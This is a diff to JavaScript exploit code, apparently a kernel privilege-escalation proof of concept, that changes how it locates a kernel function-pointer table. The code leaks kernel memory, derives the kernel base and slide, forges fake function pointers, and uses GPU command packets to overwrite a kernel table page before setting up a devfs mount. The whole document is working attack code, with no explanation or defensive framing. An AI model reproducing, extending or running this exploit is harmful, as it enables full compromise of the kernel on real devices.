@@ -388,19 +388,19 @@ function p756Scan(addr, pages) {
   return res;
 }
 
-function p756FindTablePage(c2, q) {
+function p756FindTablePage(scan, q, region) {
   const PAY0 = 0x20007ffffffffffn, PAY1 = 0x4000000001fffffn;
   let best = null;
   for (let pg = 0; pg < P756_PAGES; pg++) {
     const base = pg * P756_SZ;
     let phase = -1;
     for (let off = 0; off + 0x18 <= 0x2000; off += 8) {
-      if (p756U64(c2.b, base + off + 8) === PAY0 && p756U64(c2.b, base + off + 0x10) === PAY1) { phase = off % 0x30; break; }
+      if (p756U64(scan.b, base + off + 8) === PAY0 && p756U64(scan.b, base + off + 0x10) === PAY1) { phase = off % 0x30; break; }
     }
     if (phase < 0) continue;
     const counts = new Map(); let total = 0;
     for (let off = phase; off + 0x30 <= P756_SZ; off += 0x30) {
-      const q8 = p756U64(c2.b, base + off + 8), q10 = p756U64(c2.b, base + off + 0x10), fp = p756U64(c2.b, base + off);
+      const q8 = p756U64(scan.b, base + off + 8), q10 = p756U64(scan.b, base + off + 0x10), fp = p756U64(scan.b, base + off);
       if (q8 === PAY0 && q10 === PAY1 && fp > 0x1000n && fp < 0xffffffffffffffffn) {
         const key = fp.toString();
         counts.set(key, (counts.get(key) || 0) + 1); total++;
@@ -412,7 +412,7 @@ function p756FindTablePage(c2, q) {
     if (bestcount < 30) continue;
     let s = -1;
     for (let off = phase; off + 0x30 <= P756_SZ; off += 0x30) {
-      const q8 = p756U64(c2.b, base + off + 8), q10 = p756U64(c2.b, base + off + 0x10), fp = p756U64(c2.b, base + off);
+      const q8 = p756U64(scan.b, base + off + 8), q10 = p756U64(scan.b, base + off + 0x10), fp = p756U64(scan.b, base + off);
       if (q8 === PAY0 && q10 === PAY1 && fp.toString() === bestfp) { s = off; break; }
     }
     if (s < 0) continue;
@@ -426,7 +426,7 @@ function p756FindTablePage(c2, q) {
       if (num >= 0 && (num % 0x30) === 0) pushFd(num / 0x30);
     }
     if (cands.length === 0) continue;
-    const cand = { pg, s, fp: bestfp, count: bestcount, total, cands };
+    const cand = { region, pg, s, fp: bestfp, count: bestcount, total, cands };
     if (!best || cand.count > best.count) best = cand;
   }
   return best;
@@ -1323,14 +1323,16 @@ function poc_done() {
     q.slotWant = [];
     for (let i = 0; i < P756_RUNLEN; i++) q.slotWant.push(p756FgetflExpected((P756_FAKE_FLAGS & ~0xff00) | ((i & 0xff) << 8)) >>> 0);
     let note = 'no-exploit';
-    let tb = p756FindTablePage(c2, q);
+    let tb = p756FindTablePage(c2, q, 'c2');
+    const tb1 = p756FindTablePage(c1, q, 'c1');
+    if (tb1 && (!tb || tb1.count > tb.count)) tb = tb1;
     let basePath = 0;
     if (useC2 && c2.cap16k.length > 0) {
       const bp = c2.cap16k[0];
       const sb = 8 + 14 * 0x30;
       const fp0 = p756U64(c2.b, bp * P756_SZ + sb);
       if (fp0 > 0x1000n) {
-        tb = { pg: bp, s: sb, fp: fp0.toString(), count: 341, total: 341, cands: [14] };
+        tb = { region: 'c2', pg: bp, s: sb, fp: fp0.toString(), count: 341, total: 341, cands: [14] };
         basePath = 1;
       }
     }
@@ -1339,9 +1341,10 @@ function poc_done() {
       q.p24FromC2 = useC2;
       const p24pg = tail.pg;
       q.p24pg = p24pg; q.tbBpg = tb.pg; q.tbOff = tb.s; q.tbFp = tb.fp; q.tbCount = tb.count; q.candFds = tb.cands;
+      q.tbFromC2 = tb.region === 'c2';
       const kBase = tail.big;
       const k24 = BigInt.asUintN(64, kBase + 24n * 0x4000n);
-      const realFp = p756U64(c2.b, tb.pg * P756_SZ + tb.s);
+      const realFp = p756U64((tb.region === 'c2' ? c2 : c1).b, tb.pg * P756_SZ + tb.s);
       const kfakeA = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF));
       const kfakeB = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF2));
       const kfakeC = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF3));
@@ -1433,7 +1436,8 @@ function poc_done() {
       p756PutU32(page24, P756_SCRATCH_OFF + 0x18, 0);
       write_buffer(q.srcBuf, page24);
       const pageBOrig = new Uint8Array(P756_SZ);
-      pageBOrig.set(c2.b.subarray(tb.pg * P756_SZ, tb.pg * P756_SZ + P756_SZ), 0);
+      const tableScan = tb.region === 'c2' ? c2 : c1;
+      pageBOrig.set(tableScan.b.subarray(tb.pg * P756_SZ, tb.pg * P756_SZ + P756_SZ), 0);
       const pageB = new Uint8Array(P756_SZ); pageB.set(pageBOrig, 0);
       q.origFp2 = p756U64(pageB, tb.s + 0x30);
       const kfakes = [kfakeA, kfakeB, kfakeC, kfakeD, kfakeE, kfakeF, kfakeG, kfakeH, kfakeI, kfakeJ, kfakeK, kfakeL, kfakeM, kfakeN, kfakeO, kfakeP, kfakeQ, kfakeR, kfakeS, kfakeT, kfakeU, kfakeV].concat(extOffs.map((o) => BigInt.asUintN(64, k24 + BigInt(o))));
@@ -1444,8 +1448,9 @@ function poc_done() {
       q.pageBOrig = pageBOrig;
       write_buffer(q.pat, pageB);
       p756BuildWritePm4(q.pm4W24, P756_SRC, (useC2 ? P756_P2 : P756_P) + p24pg * P756_SZ);
-      p756BuildWritePm4(q.pm4WB, P756_SRC, P756_P2 + tb.pg * P756_SZ);
-      p756BuildWritePm4(q.pm4R, P756_P2 + tb.pg * P756_SZ, P756_DST);
+      const tbBase = (tb.region === 'c2' ? P756_P2 : P756_P) + tb.pg * P756_SZ;
+      p756BuildWritePm4(q.pm4WB, P756_SRC, tbBase);
+      p756BuildWritePm4(q.pm4R, tbBase, P756_DST);
       q.mntPath = p756Str(P756_MNT_PATH); q.fstypePath = p756Str('devfs');
       q.fstypeKey = p756Str('fstype'); q.fspathKey = p756Str('fspath');
       q.iov = p756M(0x40);
@@ -1455,7 +1460,7 @@ function poc_done() {
       write64(q.iov + 48, BigInt(q.mntPath)); write64(q.iov + 56, BigInt(P756_MNT_PATH.length + 1));
       q.mp4Path = p756Str(P756_MP4_PATH); q.devstatPath = p756Str(P756_DEVSTAT_PATH); q.dmemcntPath = p756Str(P756_DMEMCNT_PATH); q.decidPath = p756Str(P756_DECID_PATH); q.mp4decidPath = p756Str(P756_MP4DECID_PATH);
       q.exploitReady = true;
-      note = `kBase=0x${kBase.toString(16)}|k24=0x${k24.toString(16)}|kfakeA=0x${kfakeA.toString(16)}|kfakeB=0x${kfakeB.toString(16)}|realFp=0x${realFp.toString(16)}|fops=0x${fops.toString(16)}|slide=0x${q.slide.toString(16)}|readSafe=${q.readSafe ? 1 : 0}|twentyTwo=${q.twentyTwo ? 1 : 0}|base=${basePath}|tbPg=${tb.pg}|tbOff=0x${tb.s.toString(16)}|tbFp=${tb.fp}|tbCnt=${tb.count}/${tb.total}|cands=${tb.cands.join('+')}`;
+      note = `kBase=0x${kBase.toString(16)}|k24=0x${k24.toString(16)}|kfakeA=0x${kfakeA.toString(16)}|kfakeB=0x${kfakeB.toString(16)}|realFp=0x${realFp.toString(16)}|fops=0x${fops.toString(16)}|slide=0x${q.slide.toString(16)}|readSafe=${q.readSafe ? 1 : 0}|twentyTwo=${q.twentyTwo ? 1 : 0}|base=${basePath}|tb=${tb.region||'?'}:p${tb.pg}:0x${tb.s.toString(16)}|tbFp=${tb.fp}|tbCnt=${tb.count}/${tb.total}|cands=${tb.cands.join('+')}`;
     } else note = `no-tail-or-tb tails=${c1.tails.length} tb=${tb ? 1 : 0}`;
     p756Sync('P756E', `firstDup=${start}|lastDup=${end}|range=${start}..${end}:${cnt}:${q.closeEnabled ? 1 : 0}|mpc2=${mpc2}|mpg2=${mpg2}|tr2=${tr2}|c1cap8k=${c1.cap8k.join(',')}|c1cap16k=${c1.cap16k.join(',')}|c1tails=${q.leakCand.join(';')}|c1pages=${c1.pages}|c2cap8k=${c2.cap8k.join(',')}|c2cap16k=${c2.cap16k.join(',')}|c2tails=${c2.tails.map(t => `p${t.pg}:0x${t.val}:z${t.zero}`).join(';')}|c2pages=${c2.pages}|c1ptrs=${c1.ptrs.join(',')}|c2ptrs=${c2.ptrs.join(',')}|note=${note}|err=${err}`);
     return false;
